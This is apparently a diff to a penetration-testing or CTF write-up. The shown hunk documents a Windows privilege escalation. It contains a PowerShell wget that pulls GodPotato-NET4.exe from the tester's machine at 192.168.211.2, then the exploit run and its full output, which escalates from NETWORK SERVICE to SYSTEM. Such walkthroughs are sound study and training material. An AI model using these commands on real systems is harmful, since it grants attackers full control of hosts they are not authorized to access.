@@ -358,5 +358,37 @@ PS C:\ProgramData> wget http://192.168.211.2/GodPotato-NET4.exe -o GodPotato-NET
 
 Using a webserver on my machine ill transfer it to a writable dir
 
-```pytho
+```python
+PS C:\ProgramData> .\GodPotato-NET4.exe -cmd 'whoami'
+.\GodPotato-NET4.exe -cmd 'whoami'
+[*] CombaseModule: 0x140735906840576
+[*] DispatchTable: 0x140735909560856
+[*] UseProtseqFunction: 0x140735908620336
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] CreateNamedPipe \\.\pipe\f620191d-ff8d-4407-b44b-68f5b80ee815\pipe\epmapper
+[*] Trigger RPCSS
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 00000802-1328-ffff-b8c0-279dbb675e23
+[*] DCOM obj OXID: 0x9521b1ad059f0ae4
+[*] DCOM obj OID: 0x82b4bda743132f5e
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
+[*] Marshal Object bytes len: 100
+[*] UnMarshal Object
+[*] Pipe Connected!
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[*] CurrentsImpersonationLevel: Impersonation
+[*] Start Search System Token
+[*] PID : 1000 Token:0x732  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation
+[*] Find System Token : True
+[*] UnmarshalObject: 0x80070776
+[*] CurrentUser: NT AUTHORITY\SYSTEM
+[*] process start with pid 4764
+nt authority\system
+PS C:\ProgramData> 
 ```
+
+I now have code execution as `nt authority\system`
+
